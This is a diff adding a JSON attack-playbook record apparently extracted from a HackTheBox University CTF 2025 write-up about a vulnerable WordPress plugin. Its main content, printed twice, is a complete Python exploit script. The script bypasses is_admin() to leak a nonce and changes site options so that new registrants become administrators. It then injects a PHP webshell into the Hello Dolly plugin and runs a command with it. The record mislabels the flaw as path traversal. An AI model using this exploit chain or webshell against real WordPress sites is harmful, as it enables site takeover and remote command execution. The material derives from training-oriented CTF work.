@@ -1,0 +1,134 @@
+{
+  "id": "hackthebox-university-ctf-2025-7c5865791104",
+  "technique_id": "TECH-7AD3362BCFA07015",
+  "name": "Synopsis",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "path_traversal",
+  "platform": "University CTF 2025",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "PHP",
+    "Python",
+    "WordPress"
+  ],
+  "description": "Silent Snow 2nd December 2025 Prepared By: dimasmaulana Challenge Author(s): dimasmaulana Difficulty: very easy",
+  "concept": "The vulnerability lies in the admin_page method and how is_admin() works. 1. is_admin() Bypass: The is_admin() function in WordPress checks if the requested URL is an administrative page (i.e., part of /wp-admin/). It does not check if the user is authenticated as an administrator. By accessing /wp-admin/admin-ajax.php?settings=1, an attacker can satisfy the is_admin() check because the request is within the /wp-admin/ path. 2. Nonce Leak: Since admin_page renders the settings form when accessed, and we can access it unauthenticated via the method above, we can extract the valid my_plugin_nonce from the response HTML. 3. Arbitrary Option Update: The code uses update_option($_POST['my_plugin_",
+  "objective": "Reproduce the documented solution for Synopsis and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "PHP",
+    "WordPress Structure & Internals",
+    "HTTP Request Manipulation",
+    "Code Analysis"
+  ],
+  "flag_method": {
+    "method": "1. Run the exploit script against the target instance. 2. The script will register an admin user, inject a shell, and retrieve the flag.",
+    "location": "Getting the flag",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "hackthebox/university-ctf-2025",
+    "url": "https://github.com/hackthebox/university-ctf-2025/blob/9b92e41b064dcb366cb530282f6cd6bcb5e95522/web/silentsnow/README.md",
+    "author": "hackthebox",
+    "license": "not stated",
+    "path": "web/silentsnow/README.md",
+    "commit": "9b92e41b064dcb366cb530282f6cd6bcb5e95522",
+    "retrieved_at": "2026-11-27T10:23:53.020509+00:00",
+    "content_sha256": "7cfcc04413a38b83eb920ae678b13bd7e57516c6b8a9f1ba2328056f6cab43b5",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "8eb6623e31535dca55a6413b0989a6039e18f7c781da74a6fdcd6cc4a6c4eda7",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/hackthebox/university-ctf-2025/blob/9b92e41b064dcb366cb530282f6cd6bcb5e95522/web/silentsnow/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/hackthebox/university-ctf-2025/blob/9b92e41b064dcb366cb530282f6cd6bcb5e95522/web/silentsnow/README.md"
+  ],
+  "source_repository": "hackthebox/university-ctf-2025",
+  "author": "hackthebox",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:23:53.020556+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Synopsis",
+      "path_traversal",
+      "University CTF 2025"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "exploitation-script",
+      "phase": "exploitation",
+      "title": "Exploitation Script",
+      "action": "The following Python script implements the attack:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import httpx\nimport asyncio\nimport re\nimport random\nimport string\n\nURL = \"http://localhost:1337\"\n\nclass API:\n    def __init__(self, url=URL) -> None:\n        self.c = httpx.AsyncClient(base_url=url)\n        \n    async def get_nonce(self):\n        # Access admin-ajax.php to bypass is_admin() and get the nonce\n        res = await self.c.get(\"/wp-admin/admin-ajax.php?settings=1\")\n        return re.search(\"name=\\\"my_plugin_nonce\\\" value=\\\"(.*?)\\\"\", res.text).group(1)\n\n    async def settings(self, my_plugin_action, mode, nonce):\n        # Arbitrary Option Update\n        request = await self.c.post(\"/wp-admin/admin-ajax.php\", \n            params={\"settings\": \"1\"}, \n            data={\"my_plugin_action\": my_plugin_action, \"my_plugin_nonce\": nonce, \"mode\": mode},\n        )\n        return request\n\n    async def wp_register(self, username, email):\n        # Register user (becomes Admin due to default_role change)\n        # Plugin auto-logs us in\n        request = await self.c.post(\"/wp-login.php?action=register\", \n            data={\"user_login\": username, \"user_email\": email, \"wp-submit\": \"Register\"},\n        )\n        return request\n    \n    async def edit_hello_dolly_code(self, code):\n        # Get nonce for plugin editor\n        res = await self.c.get(\"/wp-admin/plugin-editor.php?file=hello.php&plugin=hello.php\")\n        \n        match = re.search(r'name=\"nonce\" value=\"([^\"]+)\"', res.text)\n        if not match:\n             match = re.search(r'value=\"([^\"]+)\" name=\"nonce\"', res.text)\n        \n        nonce = match.group(1)\n        \n        # Inject code\n        res = await self.c.post(\"/wp-admin/plugin-editor.php\", data={\n            \"_wpnonce\": nonce,\n            \"nonce\": nonce,\n            \"_wp_http_referer\": \"/wp-admin/plugin-editor.php?file=hello.php&plugin=hello.php\",\n            \"newcontent\": code,\n            \"action\": \"update\",\n            \"file\": \"hello.php\",\n            \"plugin\": \"hello.php\",\n            \"submit\": \"Update File\"\n        })\n        return res\n\nasync def main():\n    api = API()\n    print(\"[*] Getting nonce...\")\n    nonce = await api.get_nonce()\n    print(f\"[*] Nonce: {nonce}\")\n\n    print(\"[*] Enabling user registration...\")\n    await api.settings(\"users_can_register\", \"1\", nonce)\n    \n    print(\"[*] Setting default role to administrator...\")\n    await api.settings(\"default_role\", \"administrator\", nonce)\n\n    username = ''.join(random.choices(string.ascii_lowercase, k=8))\n    email = f\"{username}@example.com\"\n    print(f\"[*] Registering admin user: {username}\")\n    await api.wp_register(username, email)\n    \n    payload = \"\"\"<?php\n/**\n * Plugin Name: Hello Dolly\n */\nif (isset($_GET['cmd'])) {\n    system($_GET['cmd']);\n}\n\"\"\"\n    print(\"[*] Injecting webshell into Hello Dolly...\")\n    await api.edit_hello_dolly_code(payload)\n    \n    print(\"[*] Executing command...\")\n    res = await api.c.get(\"/wp-content/plugins/hello.php\", params={\"cmd\": \"cat /flag.txt\"})\n    print(f\"[*] Flag: {res.text.strip()}\")\n\nif __name__ == \"__main__\":\n    asyncio.run(main())",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "exploitation-script",
+      "phase": "exploitation",
+      "title": "Exploitation Script",
+      "action": "The following Python script implements the attack:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import httpx\nimport asyncio\nimport re\nimport random\nimport string\n\nURL = \"http://localhost:1337\"\n\nclass API:\n    def __init__(self, url=URL) -> None:\n        self.c = httpx.AsyncClient(base_url=url)\n        \n    async def get_nonce(self):\n        # Access admin-ajax.php to bypass is_admin() and get the nonce\n        res = await self.c.get(\"/wp-admin/admin-ajax.php?settings=1\")\n        return re.search(\"name=\\\"my_plugin_nonce\\\" value=\\\"(.*?)\\\"\", res.text).group(1)\n\n    async def settings(self, my_plugin_action, mode, nonce):\n        # Arbitrary Option Update\n        request = await self.c.post(\"/wp-admin/admin-ajax.php\", \n            params={\"settings\": \"1\"}, \n            data={\"my_plugin_action\": my_plugin_action, \"my_plugin_nonce\": nonce, \"mode\": mode},\n        )\n        return request\n\n    async def wp_register(self, username, email):\n        # Register user (becomes Admin due to default_role change)\n        # Plugin auto-logs us in\n        request = await self.c.post(\"/wp-login.php?action=register\", \n            data={\"user_login\": username, \"user_email\": email, \"wp-submit\": \"Register\"},\n        )\n        return request\n    \n    async def edit_hello_dolly_code(self, code):\n        # Get nonce for plugin editor\n        res = await self.c.get(\"/wp-admin/plugin-editor.php?file=hello.php&plugin=hello.php\")\n        \n        match = re.search(r'name=\"nonce\" value=\"([^\"]+)\"', res.text)\n        if not match:\n             match = re.search(r'value=\"([^\"]+)\" name=\"nonce\"', res.text)\n        \n        nonce = match.group(1)\n        \n        # Inject code\n        res = await self.c.post(\"/wp-admin/plugin-editor.php\", data={\n            \"_wpnonce\": nonce,\n            \"nonce\": nonce,\n            \"_wp_http_referer\": \"/wp-admin/plugin-editor.php?file=hello.php&plugin=hello.php\",\n            \"newcontent\": code,\n            \"action\": \"update\",\n            \"file\": \"hello.php\",\n            \"plugin\": \"hello.php\",\n            \"submit\": \"Update File\"\n        })\n        return res\n\nasync def main():\n    api = API()\n    print(\"[*] Getting nonce...\")\n    nonce = await api.get_nonce()\n    print(f\"[*] Nonce: {nonce}\")\n\n    print(\"[*] Enabling user registration...\")\n    await api.settings(\"users_can_register\", \"1\", nonce)\n    \n    print(\"[*] Setting default role to administrator...\")\n    await api.settings(\"default_role\", \"administrator\", nonce)\n\n    username = ''.join(random.choices(string.ascii_lowercase, k=8))\n    email = f\"{username}@example.com\"\n    print(f\"[*] Registering admin user: {username}\")\n    await api.wp_register(username, email)\n    \n    payload = \"\"\"<?php\n/**\n * Plugin Name: Hello Dolly\n */\nif (isset($_GET['cmd'])) {\n    system($_GET['cmd']);\n}\n\"\"\"\n    print(\"[*] Injecting webshell into Hello Dolly...\")\n    await api.edit_hello_dolly_code(payload)\n    \n    print(\"[*] Executing command...\")\n    res = await api.c.get(\"/wp-content/plugins/hello.php\", params={\"cmd\": \"cat /flag.txt\"})\n    print(f\"[*] Flag: {res.text.strip()}\")\n\nif __name__ == \"__main__\":\n    asyncio.run(main())",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:23:54.229676+00:00",
+  "updated_at": "2026-11-27T10:23:54.229691+00:00"
+}
